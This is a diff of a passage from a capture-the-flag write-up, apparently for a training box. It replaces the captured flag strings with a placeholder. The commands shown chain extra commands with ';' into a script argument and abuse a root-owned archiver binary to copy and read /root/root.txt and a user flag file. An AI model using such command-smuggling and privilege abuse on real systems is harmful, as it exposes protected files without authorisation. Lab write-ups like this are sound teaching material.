@@ -328,14 +328,14 @@ There is no path validation: the source and destination can be any file. Because
 └─$ python3 upload.py '/usr/local/bin/ledger-archiver /home/finance/user.txt /tmp/uf.txt; ls -la /tmp/uf.txt; cat /tmp/uf.txt'
 Archived /home/finance/user.txt -> /tmp/uf.txt
 -rw-r--r-- 1 root www-data 43 Dec  2 00:21 /tmp/uf.txt
-HMV{user-8b04d5e3775d298e78455efc5ca404d5}
+--- Objective Secured ---
 ```
 
 ```bash
 ┌──(nothspec㉿Nothspec)-[~]
 └─$ python3 upload.py '/usr/local/bin/ledger-archiver /root/root.txt /tmp/rf.txt; cat /tmp/rf.txt'
 Archived /root/root.txt -> /tmp/rf.txt
-HMV{root-9726255eec083aa56dc0449a21b33190}
+--- Objective Secured ---
 ```
 
 The `;` separates three commands: copy, check the copy's permissions, then read it. The `user.txt` copy is `-rw-r--r--`, owned by root with group `www-data`, so `www-data` can read it. The same binary opens the destination with `write` as root, so the write side is just as dangerous; only the read side is used here.
